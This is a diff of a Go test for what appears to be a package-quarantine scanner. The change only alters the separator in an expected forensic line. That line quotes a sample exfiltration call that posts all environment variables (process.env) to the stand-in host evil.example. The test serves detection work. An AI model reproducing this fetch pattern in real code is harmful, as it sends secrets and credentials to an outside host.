@@ -112,7 +112,7 @@ func TestEvaluate_BehavioralCouplingQuarantineAndForensicLines(t *testing.T) {
 	if len(dec.ForensicLines) < 2 {
 		t.Fatalf("expected forensic evidence + approve hint, got %+v", dec.ForensicLines)
 	}
-	if dec.ForensicLines[0] != `dist/index.js:42 — outbound fetch call [fetch("https://evil.example", {body: JSON.stringify(process.env)})]` {
+	if dec.ForensicLines[0] != `dist/index.js:42: outbound fetch call [fetch("https://evil.example", {body: JSON.stringify(process.env)})]` {
 		t.Fatalf("unexpected forensic line format: %q", dec.ForensicLines[0])
 	}
 	wantApprove := "douse approve cool-logger@1.0.1 --sha512 deadbeefcafebabe1234"
